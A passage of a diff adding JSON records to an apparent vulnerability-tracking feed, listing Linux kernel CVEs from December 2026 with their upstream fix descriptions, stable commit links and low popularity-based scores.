+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143442",
+      "aliases": [],
+      "title": "dmaengine: ste_dma40: Fix event group bounds",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ndmaengine: ste_dma40: Fix event group bounds\n\nThe dev_type validation can allow values whose derived event group has no\nmatching physical channel pair. d40_allocate_channel() then indexes\nphy_res with j + event_group * 2, and __d40_set_prio_rt() uses the same\ngroup to select priority and realtime registers.\n\nThe physical-mode validation also compares dev_type with the number of\nphysical channels. However, dev_type identifies an event line: DB8500 has\neight physical channels but 64 source and 64 destination event lines. The\nevent group determines which physical channel pair can serve an event, so\nthe physical channel count is not a valid dev_type limit.\n\nReject dev_type values outside the hardware event-group range, remove the\nincorrect physical channel count limit, and stop the physical-channel\nsearch before a partial final channel group can index past phy_res.",
+      "published": "2026-12-05T01:41:21.950Z",
+      "updated": "2026-12-05T03:19:56.250",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/fbd2eef9cb6621be692f5ab05ef5dd41b5d7c39a",
+        "https://git.kernel.org/stable/c/5d66d9e6b480198a371f4d0fa3747be174908a43",
+        "https://git.kernel.org/stable/c/6f957cd8c66c850845c6cd359a752e772ff10628",
+        "https://git.kernel.org/stable/c/e9d08e45b12e815484886e4d0e6f11168e9437db",
+        "https://git.kernel.org/stable/c/e66a9dbe04c71249cfb2a544c9c25d1b3b761fba"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143443",
+      "aliases": [],
+      "title": "dmaengine: ste_dma40: Fix logical channel bounds check",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ndmaengine: ste_dma40: Fix logical channel bounds check\n\nd40_validate_conf() checks the raw dev_type against num_log_chans,\nbut d40_allocate_channel() derives the lookup_log_chans index as either\n2 * dev_type or 2 * dev_type + 1.\n\nValidate the dev_type against the derived logical channel index limit so\nchannel allocation cannot write past lookup_log_chans.",
+      "published": "2026-12-05T01:41:22.860Z",
+      "updated": "2026-12-05T03:19:56.480",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/7db984d67028b356693385cdde07cda9fa9a5bf2",
+        "https://git.kernel.org/stable/c/a0a885ded032ccddee9288230c56c800ea12ed10",
+        "https://git.kernel.org/stable/c/3bdc1c521ecb24713ae31cecc550658b1b19e3fb",
+        "https://git.kernel.org/stable/c/3943d389093a64151e187682e075d8fff356b169",
+        "https://git.kernel.org/stable/c/57938e0c2a24f9f792fe9f611391ef6b58d1aa21"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143444",
+      "aliases": [],
+      "title": "SUNRPC: reject a client-side TLS alert record that is not two octets",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nSUNRPC: reject a client-side TLS alert record that is not two octets\n\ntls_alert_recv() reads two octets from the kvec it is handed and does\nnot check the length (net/handshake/alert.c). xs_sock_process_cmsg()\ncalls it for any alert record, and the alert[] buffer that\nxs_sock_recv_cmsg() supplies carries no initializer. A one-octet alert\nbody leaves the description read from uninitialized stack and reported\nthrough trace_tls_alert_recv().\n\nThe peer controls that length. Neither tls_rx_msg_size() nor\ntls_rx_one_record() enforces the two-octet Alert payload. A TLS 1.3\nrecord carrying only the inner content-type octet decrypts to a\nzero-length payload. RFC 8446 Section 5.1 requires a record with an\nAlert type to carry exactly one message, so any other length is\nmalformed. RFC 9289 Section 5 bars RPC-with-TLS from negotiating a\nversion below TLS 1.3, so no other alert framing applies.\n\nRequire exactly two octets before parsing and return -EACCES\notherwise. xs_stream_data_receive() already treats -EACCES as a fatal\nalert and reports it to the pending tasks. Gate the path on a control\nmessage rather than a positive count so that a zero-length record\nreaches the check.",
+      "published": "2026-12-05T01:41:23.766Z",
+      "updated": "2026-12-05T03:19:56.610",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/7443282c69c79d7aa665e047a51de7385639f7b0",
+        "https://git.kernel.org/stable/c/01f748ad343bccd38eff8cfcd225ed27bfe4c7a8",
+        "https://git.kernel.org/stable/c/0ad4ee432dbd3ae49685b5ed6ae8687714a3c042",
+        "https://git.kernel.org/stable/c/78628c745a47c409b072a716f491e73104706388",
+        "https://git.kernel.org/stable/c/1e87497aac8d2d4aee9b288ba43f58d1690b9a89"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143445",
+      "aliases": [],
+      "title": "soc: qcom: pmic_pdcharger_ulog: prevent work requeue during remove",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nsoc: qcom: pmic_pdcharger_ulog: prevent work requeue during remove\n\npmic_pdcharger_ulog_rpmsg_remove() cancels the delayed worker while the\nRPMsg endpoint can still deliver callbacks. The RPMsg core invokes the\ndriver remove callback before destroying the endpoint, so a response\ncallback can run after cancel_delayed_work_sync() returns and queue the\nworker again.\n\nDevice cleanup then frees the devm-allocated pmic_pdcharger_ulog while the\nrequeued delayed work still embeds and dereferences that object. KASAN\nreports a slab-use-after-free in pmic_pdcharger_ulog_work().\n\nUse disable_delayed_work_sync() to drain the worker and reject queue\nattempts that race with removal.\n\nThe issue was reproduced in four of four runs with the real target driver,\nRPMsg bus removal, endpoint teardown, workqueue code and devres cleanup.\nThe test provider delivered a valid response in the window between the\ndriver remove callback and endpoint destruction. With this change, the\nsame late callback occurred in four of four runs without a KASAN report,\nwarning, Oops or panic.\n\nThe reproducer uses a test RPMsg provider to control the teardown timing.\nNo unprivileged trigger or physical Qualcomm-device result is claimed.",
+      "published": "2026-12-05T01:41:24.834Z",
+      "updated": "2026-12-05T03:19:56.750",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/a26d6a9a7f300e688eada25d0b9385abb2b006d0",
+        "https://git.kernel.org/stable/c/cab9eebb29859acdc2869084b5a7ab24c2e276ed",
+        "https://git.kernel.org/stable/c/b093c10c2617fa2c0e09bc32d9768a1eb6beb6b4",
+        "https://git.kernel.org/stable/c/66894a1c51366cc2d5c498178105dfe3bcccc1e4"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143446",
+      "aliases": [],
+      "title": "scsi: scsi_debug: Take the zone metadata lock before the data lock",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nscsi: scsi_debug: Take the zone metadata lock before the data lock\n\nresp_comp_write() takes the data lock and then the zone metadata lock,\nwhile every other command that takes both takes the metadata lock first and\nreaches the data lock through do_device_access(). A COMPARE AND WRITE and\nany other write to the same store can therefore deadlock each other.\n\nTake the locks in the same order as everywhere else.\n\nCorrect the comment above map_region() while here: the provisioning map is\ncovered by the metadata lock rather than the data lock, which is why\nresp_unmap() takes only the metadata lock.",
+      "published": "2026-12-05T01:41:25.779Z",
+      "updated": "2026-12-05T03:19:56.880",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/8accbdee95c2b0423eea568990e20fee07a15400",
+        "https://git.kernel.org/stable/c/4eba94e6c42a9f0d2a64be82d933de640ec9da0f",
+        "https://git.kernel.org/stable/c/326123fcbda92a1e1abd61da524e2b9bd4b58259",
+        "https://git.kernel.org/stable/c/c9aedbcbff0fe31fabdea09600609eb30e05441d"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143447",
+      "aliases": [],
+      "title": "media: iris: guard against a NULL hfi_sys_ops in the interrupt handler",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nmedia: iris: guard against a NULL hfi_sys_ops in the interrupt handler\n\ncore->hfi_sys_ops is populated only during core bring-up, once the\nfirmware generation has been detected. iris_vpu_power_on() enables\ninterrupts earlier than that, so an interrupt (for instance a spurious\none) that fires in this window makes iris_hfi_isr_handler()\nunconditionally dereference a NULL core->hfi_sys_ops and panic.\n\nSkip the response handler when hfi_sys_ops has not been set up yet; the\ninterrupt is still acknowledged and the line re-enabled.",
+      "published": "2026-12-05T01:41:26.717Z",
+      "updated": "2026-12-05T03:19:56.997",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/b6cf7ae685cb3bee215de5b9cc226c1b04febf31",
+        "https://git.kernel.org/stable/c/95f9e9fc9336ca4e8fb4ff0a76ddbde2f60bdb09"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143448",
+      "aliases": [],
+      "title": "RDMA/bnxt_re: Validate SRQ max_sge at create time",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nRDMA/bnxt_re: Validate SRQ max_sge at create time\n\nbnxt_re_create_srq() stored attr.max_sge into srq->qplib_srq.max_sge\nunvalidated, which defeats the num_sge check in\nbnxt_re_post_srq_recv() since that check compares against this same\nattacker-chosen value. Reject max_sge > dev_attr->max_srq_sges at\ncreate time, and clamp dev_attr->max_srq_sges to BNXT_STATIC_MAX_SGE\nsince SRQ WQEs use the fixed-size SGE array.",
+      "published": "2026-12-05T01:41:27.660Z",
+      "updated": "2026-12-05T03:19:57.107",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/a82077712572af127f71ea5606fed8b8b1c33001",
+        "https://git.kernel.org/stable/c/5f3703d392709db88a6001275d727548008f3e19",
+        "https://git.kernel.org/stable/c/53c20bf28da4dc13146f69640833c3c53e17a0b5",
+        "https://git.kernel.org/stable/c/25fd9e64d73b0b5e8bebc05803a389324b6d1ee9",
+        "https://git.kernel.org/stable/c/1894ed9a664d19c190ce1bd2146759efbae77e4b"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143449",
+      "aliases": [],
+      "title": "bpf: Clear insn array jitted pointers on map reuse",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nbpf: Clear insn array jitted pointers on map reuse\n\nAn insn array records, per entry, the xlated offset, the jitted offset and\na jitted target pointer in ips[]. bpf_insn_array_init() runs when the map\nis bound to a program and resets only xlated_off; the jitted offset and the\nips[] pointer are left as the previous owner set them. A program can be\nverified and JITed and only then fail to load (e.g. bpf_check_tail_call()).\nBy that point bpf_prog_update_insn_ptrs() has already filled ips[] with\npointers into that program's JIT image. Thus, the map is handed back for\nreuse with the stale pointers intact. If the next program reuses the map,\nthe stale pointer survives in the now active program's jump table,\npointing into the previous, freed image. Fix by resetting the jitted offset\nand the ips[] pointer alongside the xlated offset.",
+      "published": "2026-12-05T01:41:29.210Z",
+      "updated": "2026-12-05T03:19:57.223",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/b590245a755d0fd0abdbd7924f79080db4e9862c",
+        "https://git.kernel.org/stable/c/9aa11c4656b7bd8a32869296603f117a49eadd6e"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143450",
+      "aliases": [],
+      "title": "wifi: ath12k: fix out-of-bounds access on TX stats arrays",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nwifi: ath12k: fix out-of-bounds access on TX stats arrays\n\nThe fw_tx_status[], tx_wbm_rel_source[], and tqm_rel_reason[] arrays\nare indexed directly by values read from hardware without bounds checks.\nValues at or beyond MAX_FW_TX_STATUS, HAL_WBM_REL_SRC_MODULE_MAX, or\nMAX_TQM_RELEASE_REASON respectively would write past the end of the\narrays causing memory corruption.\n\nAdd likely() bounds checks before incrementing each counter. For\ntx_wbm_rel_source[] and tqm_rel_reason[], add WARN_ON_ONCE() on the\nout-of-bounds else branch. For fw_tx_status[], no WARN_ON_ONCE is added\nsince the switch statement that follows already calls ath12k_warn() in\nits default: branch for unknown values, avoiding a double-warn.\n\nTested-on: QCN9274 hw2.0 PCI WLAN.WBE.1.6.r1-00402-QCAHKSWPL_SILICONZ-1",
+      "published": "2026-12-05T01:41:30.207Z",
+      "updated": "2026-12-05T03:19:57.337",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/1649dbcdfb1b7e16ec863d45349295d397c62451",
+        "https://git.kernel.org/stable/c/c01db9560b6109e8d202ea72bddb0c58c341698d",
+        "https://git.kernel.org/stable/c/c8f83d3389d1d1b318ac3bd2ae3d60c2862c90b4"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143451",
+      "aliases": [],
+      "title": "PCI/TPH: Validate the firmware Steering Tag response",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nPCI/TPH: Validate the firmware Steering Tag response\n\nTPH _DSM returns an eight-byte Steering Tag information buffer.  Checking\nonly the ACPI object type allows a short firmware response to be read\nbeyond the end of its buffer.\n\nFor safety, require a non-NULL buffer containing the complete value before\ncopying it. Use memcpy() so that reading the response does not depend on\nthe alignment of the firmware buffer.",
+      "published": "2026-12-05T01:41:31.113Z",
+      "updated": "2026-12-05T03:19:57.447",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/8a3019bcd8e6e9adc07b5c532b3f9345e36ba31f",
+        "https://git.kernel.org/stable/c/7a1cbdcf274ebcefc9448a7ab61aa6c1896d0545",
+        "https://git.kernel.org/stable/c/5c382ef425c875bf854d411fb0a45909878a233a"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143452",
+      "aliases": [],
+      "title": "drm/amd/display: Fix null deref of link_enc in dce110_enable_tmds_link_output",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ndrm/amd/display: Fix null deref of link_enc in dce110_enable_tmds_link_output\n\nSmatch reports that link->link_enc is unconditionally dereferenced at\nthe top of dce110_enable_tmds_link_output() while the later\nsetup_ri_pj_check_in_sw_or_hw_mode calls guard against it being NULL,\nmaking those checks contradictory.\n\nAdd an early return when link_enc is NULL and drop the redundant NULL\nchecks from the two call sites that follow, since link_enc is guaranteed\nnon-NULL past the guard",
+      "published": "2026-12-05T01:41:32.044Z",
+      "updated": "2026-12-05T03:19:57.560",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/f76834e550a9d937ed5d9089d0eba4f5f89a29c5",
+        "https://git.kernel.org/stable/c/b51576a5d53eaf53e07b07c4841f6981e542b63c"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143453",
+      "aliases": [],
+      "title": "serial: sifive: fix off-by-one in console port bounds check",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nserial: sifive: fix off-by-one in console port bounds check\n\nsifive_serial_console_ports[] is sized SIFIVE_SERIAL_MAX_PORTS (8), so\nvalid indices are 0..7. The bounds check in sifive_serial_probe() uses\n\"id > SIFIVE_SERIAL_MAX_PORTS\", which lets id == 8 pass and causes an\nout-of-bounds write in __ssp_add_console_port() through\nsifive_serial_console_ports[ssp->port.line].\n\nFix the check to use >= instead, matching the check already used in\nsifive_serial_console_setup().",
+      "published": "2026-12-05T01:41:32.995Z",
+      "updated": "2026-12-05T03:19:57.670",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/0988d793cbf0005df77db8dfca1f212fa021d018",
+        "https://git.kernel.org/stable/c/e01942c60e50f2c8344e8d7baedc6591444ab7fc",
+        "https://git.kernel.org/stable/c/8190354ecb49c643e31265f0aef8cc0b9f869f77",
+        "https://git.kernel.org/stable/c/d3156724b2f2ded36ab8af9a6dc9cd6ee1e3fa7b",
+        "https://git.kernel.org/stable/c/5ab93776d4d7b9a4cfcbc63e3a249439deac45b6",
+        "https://git.kernel.org/stable/c/4f23351fbbc90a1f0a299074f8b0dbf2d5ad94e4",
+        "https://git.kernel.org/stable/c/5c455251ccab8abc7f66f9b54c0491a63fb8b94f",
+        "https://git.kernel.org/stable/c/bf961847813d9edcb5a9c089714069428d141fa9"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143454",
+      "aliases": [],
+      "title": "RDMA/mlx5: Use DEFINE_RAW_FLEX for leftovers flow attributes",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nRDMA/mlx5: Use DEFINE_RAW_FLEX for leftovers flow attributes\n\nCommit e91fb8b9d0ed (\"RDMA/mlx5: Avoid flexible array warning\") split\nthe leftovers_specs[] array into two separate structs to silence the\nsparse \"array of flexible structures\" warning, but in doing so reversed\nthe member order: eth_flow was placed before flow_attr.\n\n_create_flow_rule() locates the flow specs with:\n\n    ib_flow = (void *)flow_attr + sizeof(*flow_attr);\n\nwhich expects the spec data to immediately follow the ib_flow_attr.\nWith the reversed order, flow_attr is the last member, so ib_flow\npoints past the end of the struct and the num_of_specs = 1 loop reads\nout-of-bounds memory (whatever static data follows in the .data\nsection), producing incorrect flow rules or a crash.\n\nRebuild the leftovers attributes with DEFINE_RAW_FLEX(), which declares\nan on-stack struct ib_flow_attr with a properly sized trailing flows[]\narray.  The ETH spec lives in flows[0].eth at exactly the offset\n_create_flow_rule() expects, so no layout-dependent composite struct is\nneeded.  This also avoids embedding a structure that contains a flexible\narray member as a non-last member, which would trigger\n-Wflex-array-member-not-at-end once the warning is enabled.",
+      "published": "2026-12-05T01:41:33.941Z",
+      "updated": "2026-12-05T03:19:57.813",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/2398e9e726cca24b2535ba2bb30ec088487602d7",
+        "https://git.kernel.org/stable/c/4a8216314e864d94cbda0c5212aab3fa2020e64c",
+        "https://git.kernel.org/stable/c/e43913aabd35eef837edef29e93f15e15bdeeacd"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143455",
+      "aliases": [],
+      "title": "thermal: gov_power_allocator: Fix NULL pointer dereference in update_tz()",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nthermal: gov_power_allocator: Fix NULL pointer dereference in update_tz()\n\npower_allocator_update_tz() unconditionally derives the trip descriptor of\nparams->trip_max as below,\n  const struct thermal_trip_desc *td = trip_to_trip_desc(params->trip_max);\nand then walks td->thermal_instances. However, params->trip_max is allowed\nto be NULL and in that case the list walk dereferences a bogus pointer\nderived from NULL which oops the kernel.\n\nget_governor_trips() picks trip_switch_on and trip_max out of the trip\ntable of the zone. When the zone has neither a passive nor an active trip\npoint, last_active is NULL and params->trip_max is left NULL. This is an\nexplicitly supported configuration, as documented in the function\nget_governor_trips() as below,\n  If there are no passive or active trip points, then the governor won't\n  do anything. In fact, its throttle function won't be called at all.\n\nReturn early from power_allocator_update_tz() when params->trip_max is NULL\nand only compute the trip descriptor after that check. There is nothing to\nupdate in that case anyway, with no trip_max and there are no thermal\ninstances for the governor to account for, num_actors stays zero and\ntotal_weight is irrelevant.",
+      "published": "2026-12-05T01:41:34.885Z",
+      "updated": "2026-12-05T03:19:57.923",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/92bbe16fa31693144e199b2843fc46e0959a6712",
+        "https://git.kernel.org/stable/c/a51779512fd1a8555f17a59f662de6b1a7db0692",
+        "https://git.kernel.org/stable/c/fc28db21ba3f6d449fa93fe1ededa3ca90310f28",
+        "https://git.kernel.org/stable/c/d3515092f1bff9cfb4d99ea82dcd4ac66f32f50d"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143456",
+      "aliases": [],
+      "title": "crypto: qat - avoid OOB read when stripping RSA leading zeros",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: qat - avoid OOB read when stripping RSA leading zeros\n\nThe logical AND operator uses short-circuit evaluation: the first\noperand is always evaluated, while the second is evaluated only if\nthe first is true. Because the first operand dereferences a pointer,\nit may cause an out-of-bounds access before the bounds check in the\nsecond operand is evaluated.\n\nResolve this by checking the vlen prior to the pointer being dereferenced.",
+      "published": "2026-12-05T01:41:35.797Z",
+      "updated": "2026-12-05T03:19:58.040",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/4bf23041536d02008610b152f3e93bee0aba872a",
+        "https://git.kernel.org/stable/c/146ed488e74edaaebdee922f82901eafa2ae1c29",
+        "https://git.kernel.org/stable/c/e27e3ede7a65e1a5e58e7a46b3e85d9cfb066c23",
